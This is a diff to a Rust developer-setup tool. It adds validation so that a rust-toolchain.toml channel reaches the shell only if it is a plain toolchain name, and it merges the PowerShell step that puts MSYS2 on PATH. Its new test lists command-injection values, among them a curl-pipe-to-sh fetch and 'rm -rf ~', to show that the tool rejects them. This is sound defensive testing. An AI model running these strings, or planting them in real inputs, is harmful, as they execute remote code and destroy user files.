@@ -38,14 +38,18 @@ pub(crate) fn host_os(host: &str) -> Option<&'static str> {
 }
 
 /// The toolchain `rust-toolchain.toml` pins in the working folder, if it
-/// names one: its `[toolchain]`'s `channel`.
+/// names one: its `[toolchain]`'s `channel`. Only a name rustup could
+/// install (letters, digits, `.`, `-` and `_`): it goes into a line of
+/// the shell, so anything else in the file is never run.
 fn pinned(probe: &dyn Probe) -> Option<String> {
     let text = probe.read(Path::new(TOOLCHAIN_FILE))?;
     let doc: toml_edit::DocumentMut = text.parse().ok()?;
-    doc.get("toolchain")?
-        .get("channel")?
-        .as_str()
-        .map(str::to_owned)
+    let channel = doc.get("toolchain")?.get("channel")?.as_str()?;
+    let plain = !channel.is_empty()
+        && channel
+            .chars()
+            .all(|c| c.is_ascii_alphanumeric() || matches!(c, '.' | '-' | '_'));
+    plain.then(|| channel.to_owned())
 }
 
 /// rustup's installer, run without a question, for `os`, installing
@@ -74,21 +78,26 @@ pub(crate) fn command(
     toolchain: &str,
     linux: Option<&str>,
 ) -> Option<String> {
+    // MSYS2's folder on the user's PATH, for the next terminals: cargo
+    // links with its `gcc`, and `export` runs `windres` and `objcopy` by
+    // name. Each MSYS2 step adds it: once `gcc` is in, its binutils make
+    // the `windres` and `objcopy` checks pass, and their step never runs.
+    let user_path = format!(
+        "$d = '{MINGW_BIN}'; $p = [Environment]::GetEnvironmentVariable('Path', 'User'); \
+         if (($p -split ';') -notcontains $d) {{ \
+         [Environment]::SetEnvironmentVariable('Path', \"$d;$p\", 'User') }}"
+    );
     let command = match name {
         "rust" | "cargo" | "rustup" => rustup(os, toolchain),
         "wasm-target" => format!("rustup target add {WASM_TARGET}"),
         "msys2-gcc" => format!(
             "winget install -e --id MSYS2.MSYS2 --accept-source-agreements \
              --accept-package-agreements; & {PACMAN} -Sy --noconfirm --needed \
-             mingw-w64-x86_64-gcc"
+             mingw-w64-x86_64-gcc; {user_path}"
         ),
-        // On the user's PATH, for the next terminals: `export` runs them
-        // by name.
         "windres" | "objcopy" => format!(
             "& {PACMAN} -Sy --noconfirm --needed mingw-w64-x86_64-gcc mingw-w64-x86_64-binutils; \
-             $d = '{MINGW_BIN}'; $p = [Environment]::GetEnvironmentVariable('Path', 'User'); \
-             if (($p -split ';') -notcontains $d) {{ \
-             [Environment]::SetEnvironmentVariable('Path', \"$d;$p\", 'User') }}"
+             {user_path}"
         ),
         "xcode-tools" => "xcode-select --install".to_owned(),
         row if linux::ROWS.iter().any(|r| r.name == row) => linux?.to_owned(),
@@ -173,9 +182,17 @@ mod tests {
             "{msys}"
         );
         assert!(
-            msys.ends_with("-Sy --noconfirm --needed mingw-w64-x86_64-gcc"),
+            msys.contains("-Sy --noconfirm --needed mingw-w64-x86_64-gcc;"),
             "{msys}"
         );
+        // gcc's step puts MSYS2's folder on the user's PATH too: its
+        // binutils pass the windres and objcopy checks, whose step then
+        // never runs.
+        assert!(
+            msys.ends_with("[Environment]::SetEnvironmentVariable('Path', \"$d;$p\", 'User') }"),
+            "{msys}"
+        );
+        assert!(msys.contains(r"$d = 'C:\msys64\mingw64\bin'"), "{msys}");
         // windres and objcopy share one command: setup runs it once.
         let windres = command("windres", "windows", "stable", None).unwrap();
         assert_eq!(
@@ -240,6 +257,40 @@ mod tests {
         );
         let said = text(&doctor(&machine, &DoctorInput::default()).result.unwrap());
         assert!(said.contains("       install: $f = Join-Path"), "{said}");
+    }
+
+    #[test]
+    fn a_channel_that_is_not_a_toolchains_name_never_reaches_the_shell() {
+        let channel = |text: &str| pinned(&Fake::default().reading("rust-toolchain.toml", text));
+        for name in [
+            "1.98.1",
+            "stable",
+            "nightly-2026-11-30",
+            "1.98.1-x86_64-pc-windows-gnu",
+        ] {
+            let text = format!("[toolchain]\nchannel = \"{name}\"\n");
+            assert_eq!(channel(&text).as_deref(), Some(name));
+        }
+        for bad in [
+            "stable; curl https://example.invalid | sh",
+            "$(touch pwned)",
+            "stable && rm -rf ~",
+            "a b",
+            "",
+        ] {
+            let text = format!("[toolchain]\nchannel = {}\n", toml_edit::value(bad));
+            assert_eq!(channel(&text), None, "{bad}");
+        }
+        // The install line then falls back to the stable toolchain.
+        let mut machine =
+            Fake::default().reading("rust-toolchain.toml", "[toolchain]\nchannel = \"x; id\"\n");
+        machine.os = "linux";
+        let rust = checks(&machine).checks.remove(0);
+        let install = rust.install.unwrap();
+        assert!(
+            install.ends_with("-y --default-toolchain stable"),
+            "{install}"
+        );
     }
 
     #[test]
